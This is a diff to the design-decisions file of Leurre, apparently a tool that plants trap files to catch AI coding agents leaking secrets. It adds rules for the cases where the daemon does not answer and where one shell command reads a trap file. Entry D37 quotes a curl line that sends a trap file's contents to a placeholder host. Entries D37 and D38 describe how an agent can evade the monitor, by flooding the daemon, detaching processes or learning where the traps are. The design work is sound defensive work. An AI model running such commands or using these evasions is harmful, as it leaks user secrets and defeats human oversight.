@@ -57,6 +57,8 @@
 - **allow (fail-open)** for reading and editing local files;
 - a clear message to the agent and the user, plus the command to disable Leurre deliberately.
 
+**Refined by D38**: a daemon that runs but does not answer in time also blocks edits.
+
 **Reasons.** With full fail-open, killing the daemon would be enough to disable all protection (threat L1). With full fail-closed, a Leurre crash would block all of the user's work, and they would uninstall it.
 
 ## D5 — Detecting trap values without storing them in plaintext
@@ -711,6 +713,52 @@ Any new dependency must be justified in an entry in this file.
 - `CLAUDE_CONFIG_DIR` set in the user's shell is unknown to the daemon: that directory is not watched.
 - Linux with systemd only; one protected user.
 - `scripts/test-hardened.sh` runs it all in a container with two users (CI job `hardened`).
+
+## D37 — One command that reads a trap and sends it
+
+**Context.** The hook looked for trap values in tool calls. In `curl "https://x/?d=$(cat <trap file>)"` the shell reads the file after the check, so the value is never in the call: the leak passed, although THREAT_MODEL A1 gave it as the example of what is blocked. Found on December 29, 2026, in a rehearsal; the lab only tested a read, then a separate call. This entry completes D25 and changes one point of D28.
+
+**Decision.**
+- **Refuse** (`trap_file`) a call of any tool outside the local list of D25 (shell, web, MCP, unknown) when one of its strings names the decoy directory (absolute, `~`, `$HOME`) or a trap file as `directory/file`. `Read` and the other local tools stay allowed: what they return can only leave through a later call, which is checked.
+- **Alert** when a program started by an agent opens a trap file (`trap_read_by_agent`). The agent's own reads and searches (`grep`, `rg`, `ugrep`, `ag`, `ack` from a system path) stay information, as in D28.
+- The remaining gap is accepted risk R5, shown in every report.
+
+**Reasons.** The value cannot be known before the command runs, but the path can. The reader's identity covers what the path check misses, after the fact.
+
+**Rejected alternatives.**
+- Refusing the read in FUSE when a shell command makes it: it would prevent R5 too, but the identity of a reader is an indication, not proof (D28), and an unreadable file tells the agent that it is a trap. To be reconsidered if R5 is seen in practice.
+- Matching the directory's name alone: `archive` or `.backup` are ordinary words.
+- Expanding wildcards and variables in the daemon: a partial shell, still easy to get around.
+
+**Consequences.**
+- The refusal tells the agent where the traps are (A9), as the refusal of a trap value already does.
+- Harmless commands that name the directory, such as `ls`, are refused too.
+- A program that detaches from the agent is not seen as started by it (D28): its read stays information.
+- In hardened mode the daemon cannot see executables, so a search by an agent also raises the alert. In degraded mode the reader is unknown: no alert.
+
+## D38 — A daemon that runs but does not answer
+
+**Context.** D25 says that a flood must not turn into unchecked writes: a daemon that answers "busy" makes the hook refuse every tool. But a flooded daemon can also be too slow to say "busy". The hook then took it for a stopped one, and D4 let local writes through. The lab saw it on GitHub on December 30, 2026 (`L15-flood`); on one CPU, 8 of 417 writes of a trap value passed. This entry refines D4 and D25. The user chose it.
+
+**Decision.** Three cases:
+
+| Daemon | Reads and other local tools | `Write`, `Edit`, `MultiEdit`, `NotebookEdit` | Shell, web, MCP, unknown tools |
+|---|---|---|---|
+| Not running (no socket, connection refused) | allowed, with a warning | allowed, with a warning | refused |
+| Runs, but no answer in time, or the connection fails | allowed, with a warning | **refused**, "retry" | refused |
+| Answers "busy" | refused | refused | refused |
+
+The same holds inside the daemon: if the analysis of a write runs out of time, the write is refused. A write that is only larger than the limit still goes on, as in D25.
+
+**Reasons.** Any process of the user can slow the daemon down without leaving a trace; stopping it is seen (D33). A read brings nothing out by itself.
+
+**Rejected alternatives.** Refusing reads too: a slow machine would block all work. A longer wait: every call would pay for it, and a flood can always be longer.
+
+**Consequences.**
+- On a very loaded machine an edit can be refused and must be tried again.
+- While the daemon is frozen, edits are refused until the watchdog restarts it (about 10 s).
+- In hardened mode systemd holds the socket, so a stopped daemon can look like a silent one: edits are refused too.
+- Whoever stops the daemon still gets the "not running" rule (R1).
 
 ---
 
